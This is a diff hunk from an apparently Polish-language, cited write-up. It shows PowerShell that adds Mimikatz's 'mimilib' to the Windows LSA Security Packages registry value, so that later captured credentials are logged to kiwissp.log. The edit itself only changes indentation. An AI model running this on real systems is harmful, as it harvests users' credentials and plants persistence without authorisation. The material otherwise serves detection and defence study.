@@ -19,7 +19,7 @@ Typowa istniejąca wartość może zawierać pakiety takie jak `kerberos`, `msv1
 Dodaj `mimilib` bez zastępowania istniejących pakietów:
 ```powershell
 if ($packages -notcontains 'mimilib') {
-Set-ItemProperty -Path $lsaPath -Name 'Security Packages' -Value ($packages + 'mimilib')
+    Set-ItemProperty -Path $lsaPath -Name 'Security Packages' -Value ($packages + 'mimilib')
 }
 ```
 Po ponownym uruchomieniu pakiet jest ładowany do LSA, a kolejne przechwycone dane uwierzytelniające są zapisywane przez tę implementację w pliku `C:\Windows\System32\kiwissp.log`.<sup>[[2]](#references)[[3]](#references)</sup>
